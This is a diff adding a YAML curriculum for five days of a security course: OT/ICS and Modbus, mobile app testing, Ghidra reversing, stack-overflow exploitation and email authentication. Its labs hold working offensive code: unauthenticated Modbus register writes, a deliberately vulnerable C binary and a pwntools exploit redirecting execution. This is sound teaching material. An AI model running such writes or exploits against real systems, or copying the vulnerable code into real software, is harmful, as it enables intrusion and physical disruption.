@@ -1,0 +1,501 @@
+- day: 91
+  title: IoT, OT and ICS Security
+  hook: Power grids, factories, hospitals and smart meters run on operational technology where a cyberattack can have physical consequences. Learn how OT differs from IT and how to protect it.
+  level: Intermediate–Advanced
+  time: 90 min
+  lab: Modbus simulator in Docker, Wireshark
+  goals:
+    - Explain how OT and ICS differ from IT — priorities, lifecycles, protocols
+    - Describe the Purdue model and IT/OT segmentation
+    - Recognise industrial protocols — Modbus, DNP3, IEC 61850, OPC UA
+    - Understand IoT device weaknesses and firmware risks
+    - Apply OT security practices from IEC 62443
+  why:
+    - Physical consequences | Attacks on grids and plants can cut power, stop production or endanger lives.
+    - Critical infrastructure is targeted | Nation-state groups have repeatedly targeted power and water utilities worldwide.
+    - Regulators are watching | India’s CERT-In and sector regulators, and global standards like IEC 62443, set OT security expectations.
+  concepts:
+    - type: compare
+      eyebrow: Priorities
+      title: IT versus OT priorities
+      labels: [IT, OT]
+      left:
+        - Confidentiality first
+        - Patch monthly; reboot when needed
+        - Devices replaced every 3–5 years
+        - Active scanning is routine
+      right:
+        - Safety and availability first
+        - Patching needs downtime and vendor approval
+        - Devices run for 15–30 years
+        - Active scanning can crash PLCs — use passive monitoring
+    - type: steps
+      eyebrow: Purdue model
+      title: The Purdue reference model
+      steps:
+        - Level 4–5 | Enterprise IT — ERP, email, internet
+        - Level 3.5 | IT/OT DMZ — the only bridge between worlds
+        - Level 3 | Site operations — historians, MES
+        - Level 2 | Supervisory — SCADA, HMI
+        - Level 0–1 | Control — PLCs, RTUs, sensors, actuators
+    - type: table
+      eyebrow: Protocols
+      title: Industrial protocols and their weaknesses
+      head: [Protocol, Used in, Security note]
+      widths: [2.4, 4.0, 5.73]
+      rows:
+        - Modbus TCP (502) | Manufacturing, utilities | No authentication — anyone on the network can write registers
+        - DNP3 (20000) | Electric and water utilities | Secure Authentication exists but is rarely deployed
+        - IEC 61850 / GOOSE | Substations | Time-critical multicast — hard to protect with normal controls
+        - OPC UA (4840) | Modern industrial integration | Supports certificates and encryption — configure them
+        - DLMS/COSEM | Smart electricity meters | Security suites with authentication and encryption — key management matters
+    - type: cards
+      eyebrow: IoT
+      title: Why IoT devices are easy targets
+      cards:
+        - Default credentials | admin/admin still ships on many devices.
+        - Old firmware | Vendors stop updating; users never patch.
+        - Exposed services | Telnet, UPnP and web panels open to the internet.
+        - Insecure updates | Unsigned firmware can be replaced.
+        - Botnets | Mirai-style malware turns devices into DDoS armies.
+        - Defenses | Segment, change defaults, inventory and monitor passively.
+  labs:
+    - title: Talk Modbus to a simulated PLC
+      goal: Lab simulator only — never touch real industrial equipment.
+      code: |
+        docker run -d --name plc -p 127.0.0.1:5020:5020 oitc/modbus-server
+        pip install pymodbus --break-system-packages
+        python3 -c "from pymodbus.client import ModbusTcpClient as C; c=C('127.0.0.1',port=5020); c.connect(); print(c.read_holding_registers(0, count=5).registers)"
+        # No authentication — writing a value is just as easy
+        python3 -c "from pymodbus.client import ModbusTcpClient as C; c=C('127.0.0.1',port=5020); c.connect(); c.write_register(1, 999); print(c.read_holding_registers(0, count=5).registers)"
+    - title: Watch it passively
+      goal: OT monitoring is passive — capture and decode, don’t scan.
+      code: |
+        sudo tcpdump -i lo -w modbus.pcap port 5020 &
+        # Re-run the read and write commands above, then
+        tshark -r modbus.pcap -d tcp.port==5020,mbtcp -Y mbtcp -T fields -e mbtcp.trans_id -e modbus.func_code -e modbus.reference_num
+        # Function code 6 = write single register — alert on unexpected writes
+  do:
+    - Segment OT behind an IT/OT DMZ
+    - Monitor OT networks passively
+    - Keep an accurate OT asset inventory
+    - Coordinate any change with operations and safety teams
+  avoid:
+    - Active scanning of live PLCs
+    - Direct internet or IT access to OT devices
+    - Default passwords on HMIs and gateways
+    - Applying IT patch cycles blindly to OT
+  cheat:
+    - Modbus TCP 502 / DNP3 20000 / OPC UA 4840 ~~ Common OT ports
+    - pymodbus ~~ Python Modbus client for labs
+    - tshark -d tcp.port==P,mbtcp ~~ Decode Modbus on a custom port
+    - IEC 62443 ~~ Industrial security standard series
+    - Shodan port:502 ~~ How exposed OT is found (research only)
+  quiz:
+    - What is the top priority in OT security? | Safety and availability of the physical process.
+    - Why is active scanning risky in OT networks? | Fragile legacy controllers can crash or misbehave under unexpected traffic.
+    - What security does plain Modbus TCP provide? | None — no authentication or encryption.
+  challenge: Design a segmented network for a small utility substation using the Purdue model, with an IT/OT DMZ and passive monitoring.
+  deliver: A diagram and allowed-flow table in days/day-091.
+
+- day: 92
+  title: Mobile Security for Android and iOS
+  hook: Phones hold our banking, identity and work email. Learn the Android and iOS security models, analyse an app with MobSF and test the OWASP Mobile Top 10.
+  level: Intermediate
+  time: 120 min
+  lab: MobSF in Docker, Android emulator, a deliberately vulnerable app
+  goals:
+    - Compare Android and iOS security architectures
+    - Run static analysis of an APK with MobSF
+    - Inspect app traffic through a proxy
+    - Find insecure storage and hard-coded secrets
+    - Map findings to the OWASP Mobile Top 10
+  why:
+    - Mobile-first users | In India, most people bank and pay through mobile apps.
+    - Secrets in apps | API keys and backend URLs are often hard-coded in mobile apps.
+    - Banking malware | Android banking trojans abuse accessibility services and overlays.
+  concepts:
+    - type: compare
+      eyebrow: Platforms
+      title: Android versus iOS security models
+      labels: [Android, iOS]
+      left:
+        - Linux kernel with SELinux and app sandboxes
+        - Permissions granted at runtime
+        - Sideloading possible — malware risk
+        - Play Protect and Play Integrity API
+      right:
+        - Strict sandbox and code signing for every app
+        - App Store review and notarisation
+        - Keychain and Secure Enclave for secrets
+        - Sideloading limited (alternative stores only in some regions)
+    - type: table
+      eyebrow: OWASP Mobile Top 10
+      title: OWASP Mobile Top 10 — 2024
+      head: [ID, Risk]
+      widths: [1.6, 10.53]
+      rows:
+        - M1 | Improper Credential Usage
+        - M2 | Inadequate Supply Chain Security
+        - M3 | Insecure Authentication and Authorization
+        - M4 | Insufficient Input and Output Validation
+        - M5 | Insecure Communication
+        - M6 | Inadequate Privacy Controls
+        - M7 | Insufficient Binary Protections
+        - M8 | Security Misconfiguration
+        - M9 | Insecure Data Storage
+        - M10 | Insufficient Cryptography
+    - type: cards
+      eyebrow: Testing
+      title: Mobile testing toolkit
+      cards:
+        - MobSF | Automated static and dynamic analysis for APK and IPA files.
+        - jadx | Decompile Android apps back to readable Java.
+        - apktool | Unpack resources and the manifest.
+        - Frida | Hook functions at runtime — bypass checks in labs.
+        - Burp Suite | Intercept app traffic with a trusted CA.
+        - adb | Talk to Android devices and emulators.
+  labs:
+    - title: Static analysis with MobSF
+      goal: Use a deliberately vulnerable APK such as InsecureBankv2 or DIVA.
+      code: |
+        docker run -d --name mobsf -p 127.0.0.1:8000:8000 opensecurity/mobile-security-framework-mobsf
+        # Upload the APK at http://127.0.0.1:8000 — review the security score and findings
+        apktool d diva.apk -o diva-src
+        grep -i "debuggable\|allowBackup\|exported" diva-src/AndroidManifest.xml
+    - title: Hunt for secrets and insecure storage
+      goal: Decompile and search; then check what the app writes on the device.
+      code: |
+        jadx -d diva-java diva.apk
+        grep -rniE "api[_-]?key|secret|password|https?://" diva-java/sources | head
+        # On an emulator — files the app stored
+        adb shell run-as jakhar.aseem.diva ls -la shared_prefs databases
+        adb shell run-as jakhar.aseem.diva cat shared_prefs/jakhar.aseem.diva_preferences.xml
+    - title: Intercept app traffic
+      goal: Route the emulator through Burp.
+      code: |
+        adb shell settings put global http_proxy 10.0.2.2:8081
+        # Install Burp’s CA (user certificate) on the emulator, then use the app
+        adb shell settings put global http_proxy :0
+        # Apps that pin certificates need Frida-based bypasses — lab apps only
+  do:
+    - Store secrets in Keystore or Keychain
+    - Use TLS everywhere and consider pinning for high-risk apps
+    - Keep sensitive logic on the server
+    - Test with MobSF in CI
+  avoid:
+    - Hard-coding API keys in apps
+    - android:debuggable or allowBackup true in release builds
+    - Storing tokens in plain shared preferences
+    - Sideloading apps from unknown sources
+  cheat:
+    - apktool d APP.apk ~~ Unpack resources and manifest
+    - jadx -d OUT APP.apk ~~ Decompile to Java
+    - adb shell run-as PKG ~~ Access an app’s private files (debuggable)
+    - adb shell settings put global http_proxy H:P ~~ Proxy an emulator
+    - MobSF ~~ Automated mobile security analysis
+  quiz:
+    - Where should an Android app store secrets? | In the Android Keystore, not in code or shared preferences.
+    - What does android:allowBackup=true risk? | App data can be extracted through device backups.
+    - Which OWASP Mobile risk covers hard-coded credentials? | M1 — Improper Credential Usage.
+  challenge: Analyse a vulnerable APK with MobSF and manual tools and write up five findings mapped to the OWASP Mobile Top 10.
+  deliver: A mobile assessment report in days/day-092.
+
+- day: 93
+  title: Reverse Engineering with Ghidra
+  hook: Reverse engineering lets you understand software without its source code — essential for malware analysis, vulnerability research and CTFs. Learn assembly basics and Ghidra.
+  level: Advanced
+  time: 150 min
+  lab: Ghidra, gdb with pwndbg, simple crackme binaries
+  goals:
+    - Read basic x86-64 assembly — registers, stack, calls
+    - Navigate Ghidra’s disassembly and decompiler
+    - Rename variables and functions to rebuild meaning
+    - Solve a crackme by finding the key check
+    - Debug a binary with gdb to confirm behaviour
+  why:
+    - Malware needs it | Advanced malware analysis requires reading compiled code.
+    - Vulnerability research | Finding bugs in closed-source software starts with reversing.
+    - CTF staple | Reverse engineering is a core CTF category (Day 97).
+  concepts:
+    - type: table
+      eyebrow: Assembly basics
+      title: x86-64 essentials
+      head: [Item, Meaning]
+      widths: [3.4, 8.73]
+      monoFirst: true
+      rows:
+        - rax, rbx, rcx, rdx | General-purpose registers; rax holds return values
+        - rdi, rsi, rdx, rcx | First function arguments (Linux System V calling convention)
+        - rsp / rbp | Stack pointer and base pointer
+        - rip | Instruction pointer — the next instruction
+        - mov / lea | Copy data / calculate an address
+        - cmp + je / jne | Compare, then jump if equal or not equal
+        - call / ret | Call a function / return to the caller
+    - type: steps
+      eyebrow: Workflow
+      title: A reversing workflow
+      steps:
+        - Triage | file, strings, checksec — what are we dealing with?
+        - Find main | Entry point to main and interesting strings
+        - Decompile | Read Ghidra’s C-like output
+        - Annotate | Rename variables and functions as you understand them
+        - Confirm | Debug dynamically to verify your theory
+    - type: cards
+      eyebrow: Tools
+      title: Reverse engineering tools
+      cards:
+        - Ghidra | Free NSA-developed disassembler and decompiler.
+        - IDA Free / Binary Ninja | Popular alternatives.
+        - gdb + pwndbg | Linux debugging with helpful context.
+        - x64dbg | Windows debugger.
+        - checksec | Shows binary protections — NX, PIE, canary, RELRO.
+        - Cutter (rizin) | Free GUI reverse engineering platform.
+  labs:
+    - title: Build and triage a crackme
+      goal: Compile your own simple target so you know the answer.
+      code: |
+        cat > crackme.c << 'EOF'
+        | #include <stdio.h>
+        | #include <string.h>
+        | int check(const char *k){ return strlen(k)==8 && k[0]=='N' && k[7]=='7' && !strncmp(k+1,"ullRo",5); }
+        | int main(int c,char**v){ puts(c>1 && check(v[1]) ? "Access granted" : "Wrong key"); }
+        | EOF
+        gcc -O0 -o crackme crackme.c && strip crackme
+        file crackme && checksec --file=crackme && strings crackme | head
+    - title: Analyse in Ghidra
+      goal: Import, auto-analyse and read the decompiled check function.
+      shell: none
+      code: |
+        | 1. ghidraRun → New Project → Import crackme → Analyze (defaults)
+        | 2. Window → Defined Strings → find "Access granted" → follow the reference
+        | 3. The caller of puts is main; double-click the function called before it
+        | 4. Decompiler shows strlen(k)==8, k[0]=='N', k[7]=='7', strncmp(k+1,"ullRo",5)
+        | 5. Rename the function to check_key and its parameter to key
+        | 6. Reconstruct the key: N + ullRo + ? + 7 — what fits?
+    - title: Confirm with gdb
+      goal: Break on strncmp and watch the comparison happen.
+      code: |
+        gdb -q ./crackme
+        | pwndbg> break strncmp
+        | pwndbg> run NullRoX7
+        | pwndbg> x/s $rdi
+        | pwndbg> x/s $rsi
+        ./crackme NullRou7
+        > Access granted
+  do:
+    - Rename everything as you understand it
+    - Start from strings and imports, not instruction one
+    - Confirm theories dynamically
+    - Practise with crackmes.one and CTF challenges
+  avoid:
+    - Reversing software when the licence or law forbids it
+    - Reading every instruction linearly
+    - Trusting decompiler output blindly — check the assembly
+    - Running unknown binaries outside a VM
+  cheat:
+    - checksec --file=BIN ~~ Binary protections
+    - objdump -d -M intel BIN | less ~~ Quick disassembly
+    - ghidraRun ~~ Start Ghidra
+    - gdb -q BIN / break FUNC / run ARGS ~~ Debug a binary
+    - x/s $rdi ~~ Show the string at the first argument
+  quiz:
+    - Which register holds a function’s return value on x86-64? | rax.
+    - What do cmp followed by jne do? | Compare two values and jump if they are not equal.
+    - Why confirm Ghidra’s output in a debugger? | Decompilers can be wrong; running the code shows actual behaviour.
+  challenge: Solve three beginner crackmes from crackmes.one using Ghidra and gdb, and write how you found each key.
+  deliver: Annotated screenshots and solutions in days/day-093.
+
+- day: 94
+  title: Binary Exploitation Basics
+  hook: How does a buffer overflow turn into code execution? Today you exploit a simple stack overflow in a lab binary — and see exactly why modern protections exist.
+  level: Advanced
+  time: 150 min
+  lab: Linux VM, gcc, gdb with pwndbg, pwntools
+  goals:
+    - Explain stack memory layout and how overflows corrupt it
+    - Find the offset to the saved return address
+    - Redirect execution to a win function with pwntools
+    - Explain NX, ASLR, stack canaries and PIE and how they block exploits
+    - Understand ROP at a conceptual level
+  why:
+    - Memory bugs still matter | Memory-safety bugs make up a large share of serious vulnerabilities in C and C++ code.
+    - Why Rust is spreading | Understanding these bugs explains the industry shift to memory-safe languages.
+    - CTF pwn category | Binary exploitation is a core CTF skill (Day 97).
+  concepts:
+    - type: steps
+      eyebrow: Stack layout
+      title: What sits on the stack in a function call
+      steps:
+        - Arguments | Passed in registers, extras on the stack
+        - Return address | Where to go when the function ends
+        - Saved rbp | The caller’s frame pointer
+        - Canary | Random value checked before return (if enabled)
+        - Local buffer | char buf[64] — the overflow starts here
+    - type: table
+      eyebrow: Mitigations
+      title: Protections and what they stop
+      head: [Protection, What it does, Bypass idea]
+      widths: [2.6, 5.0, 4.53]
+      rows:
+        - Stack canary | Detects overwritten return paths | Leak the canary first
+        - NX / DEP | Stack is not executable | Return-oriented programming (ROP)
+        - ASLR | Randomises library and stack addresses | Leak an address
+        - PIE | Randomises the program’s own code address | Leak a code pointer
+        - RELRO | Makes the GOT read-only | Target other function pointers
+    - type: points
+      eyebrow: Prevention
+      title: How developers prevent memory bugs
+      points:
+        - Use memory-safe languages like Rust, Go, Java or C# for new code
+        - Avoid gets, strcpy and sprintf — use bounded functions
+        - Compile with -fstack-protector-strong, -D_FORTIFY_SOURCE=3, PIE and full RELRO
+        - Fuzz parsers with AFL++ or libFuzzer
+        - Run sanitisers like AddressSanitizer in testing
+      key: Exploit mitigations raise the cost of attacks; memory-safe languages remove whole bug classes. Governments and industry now actively push memory-safety roadmaps.
+  labs:
+    - title: Build a vulnerable lab binary
+      goal: Protections deliberately disabled so you can see the core idea.
+      code: |
+        cat > vuln.c << 'EOF'
+        | #include <stdio.h>
+        | #include <stdlib.h>
+        | void win(){ puts("You redirected execution!"); exit(0); }
+        | void vuln(){ char buf[64]; gets(buf); }
+        | int main(){ vuln(); puts("Normal exit"); }
+        | EOF
+        gcc -fno-stack-protector -no-pie -z execstack -o vuln vuln.c 2>/dev/null
+        checksec --file=vuln
+    - title: Find the offset
+      goal: A cyclic pattern shows exactly which bytes overwrite the return address.
+      code: |
+        pip install pwntools --break-system-packages
+        python3 -c "from pwn import *; print(cyclic(120).decode())" > pattern.txt
+        gdb -q ./vuln -ex "run < pattern.txt" -ex "x/wx \$rsp" -ex quit
+        python3 -c "from pwn import *; print(cyclic_find(0x61616173))"
+        > 72
+    - title: Redirect execution to win
+      goal: Overwrite the return address with win’s address.
+      code: |
+        python3 - << 'EOF'
+        | from pwn import *
+        | elf = ELF("./vuln")
+        | ret = ROP(elf).find_gadget(["ret"])[0]          # stack alignment
+        | payload = b"A" * 72 + p64(ret) + p64(elf.symbols["win"])
+        | p = process("./vuln"); p.sendline(payload); print(p.recvall().decode())
+        | EOF
+        > You redirected execution!
+  do:
+    - Practise only on your own or CTF binaries
+    - Check protections with checksec first
+    - Learn to read crash state in gdb
+    - Compile production code with all mitigations on
+  avoid:
+    - Using gets or unbounded copies in real code
+    - Disabling mitigations outside the lab
+    - Copying exploits without understanding them
+    - Testing exploits on systems you don’t own
+  cheat:
+    - checksec --file=BIN ~~ Which protections are on
+    - cyclic N / cyclic_find(VAL) ~~ Find overflow offsets (pwntools)
+    - ELF(BIN).symbols["func"] ~~ Function addresses
+    - p64(addr) ~~ Pack an address as 8 little-endian bytes
+    - gcc -fstack-protector-strong -D_FORTIFY_SOURCE=3 -pie ~~ Safer builds
+  quiz:
+    - What does a stack canary detect? | That a buffer overflow overwrote data between the buffer and the return address.
+    - Why does NX stop simple shellcode exploits? | The stack isn’t executable, so injected code there can’t run.
+    - What is ROP? | Chaining existing code snippets ending in ret to perform actions without injecting new code.
+  challenge: Recompile vuln.c with protections on one at a time and document which step of your exploit each protection breaks.
+  deliver: A table of protection versus exploit result in days/day-094.
+
+- day: 95
+  title: Email Security — SPF, DKIM and DMARC
+  hook: Email is still the number-one delivery route for attacks. Learn how SPF, DKIM and DMARC stop spoofing, how to read their results and how to deploy them without breaking mail.
+  level: Intermediate
+  time: 90 min
+  lab: dig, a domain you control, mail headers
+  goals:
+    - Explain how SPF, DKIM and DMARC work together
+    - Read and write SPF, DKIM and DMARC DNS records
+    - Interpret Authentication-Results headers
+    - Roll out DMARC from none to reject safely
+    - Know BIMI, MTA-STS and other email protections
+  why:
+    - Spoofing is easy without them | Anyone can send mail claiming to be your domain if DMARC isn’t enforced.
+    - Big senders require it | Google and Yahoo require SPF, DKIM and DMARC for bulk senders.
+    - Business email compromise | Lookalike and spoofed domains drive costly payment fraud.
+  concepts:
+    - type: table
+      eyebrow: The three records
+      title: SPF, DKIM and DMARC
+      head: [Record, Proves, Example]
+      widths: [1.8, 4.4, 5.93]
+      rows:
+        - SPF | This server may send for the domain | v=spf1 include:_spf.google.com -all
+        - DKIM | The message was signed by the domain and not altered | selector._domainkey TXT holding the public key
+        - DMARC | Policy when SPF or DKIM fail and alignment with the From domain | v=DMARC1; p=reject; rua=mailto:dmarc@example.com
+    - type: steps
+      eyebrow: Rollout
+      title: Rolling DMARC out safely
+      steps:
+        - Inventory | List every service that sends as your domain
+        - p=none | Monitor with aggregate reports for a few weeks
+        - Fix | Add SPF includes and DKIM for each sender
+        - p=quarantine | Gradually, using pct= to ramp up
+        - p=reject | Spoofed mail is blocked
+    - type: cards
+      eyebrow: More controls
+      title: Beyond the big three
+      cards:
+        - Alignment | DMARC passes only when SPF or DKIM domain matches the visible From.
+        - MTA-STS and TLS-RPT | Force TLS between mail servers and report failures.
+        - BIMI | Shows your verified logo — needs DMARC enforcement.
+        - Lookalike monitoring | Watch for newly registered similar domains.
+        - Banners | Mark external emails for users.
+        - Sandboxing | Detonate attachments and rewrite links.
+  labs:
+    - title: Check a domain’s email security
+      goal: Look at a big brand, then your own domain.
+      code: |
+        D=google.com
+        dig +short TXT $D | grep spf1
+        dig +short TXT _dmarc.$D
+        dig +short TXT 20230601._domainkey.gmail.com | head -c 120; echo
+        dig +short TXT _mta-sts.$D
+    - title: Read authentication results
+      goal: In Gmail use Show original; in Outlook view message source.
+      code: |
+        grep -i -A4 "^Authentication-Results:" message.eml
+        > spf=pass smtp.mailfrom=example.com
+        > dkim=pass header.d=example.com
+        > dmarc=pass (p=REJECT) header.from=example.com
+    - title: Publish records for your domain
+      goal: Start DMARC in monitoring mode — never jump straight to reject.
+      shell: none
+      code: |
+        | example.com.          TXT  "v=spf1 include:_spf.google.com include:sendgrid.net -all"
+        | _dmarc.example.com.   TXT  "v=DMARC1; p=none; rua=mailto:dmarc-reports@example.com; fo=1"
+        | Later:                p=quarantine; pct=25  →  pct=100  →  p=reject
+        | Parse rua reports with a free analyser (for example parsedmarc)
+  do:
+    - Publish SPF, DKIM and DMARC for every domain — including ones that don’t send mail
+    - Move DMARC to p=reject after monitoring
+    - Inventory all third-party senders
+    - Monitor lookalike domains
+  avoid:
+    - SPF with +all or more than 10 DNS lookups
+    - Jumping straight to p=reject without monitoring
+    - Forgetting parked domains — attackers spoof them
+    - Trusting display names
+  cheat:
+    - dig +short TXT DOMAIN | grep spf ~~ SPF record
+    - dig +short TXT _dmarc.DOMAIN ~~ DMARC policy
+    - dig +short TXT SELECTOR._domainkey.DOMAIN ~~ DKIM public key
+    - v=spf1 -all ~~ SPF for domains that never send mail
+    - "v=DMARC1; p=reject; ~~ Enforced DMARC"
+  quiz:
+    - What does DMARC add on top of SPF and DKIM? | A policy for failures and the requirement that the authenticated domain aligns with the visible From domain.
+    - Why start DMARC at p=none? | To collect reports and fix legitimate senders before blocking anything.
+    - What SPF record suits a domain that never sends email? | v=spf1 -all, plus a DMARC p=reject record.
+  challenge: Audit the email security of five Indian companies’ public domains — SPF, DKIM, DMARC policy and MTA-STS — and rank them.
+  deliver: A comparison table (public DNS data only) in days/day-095.
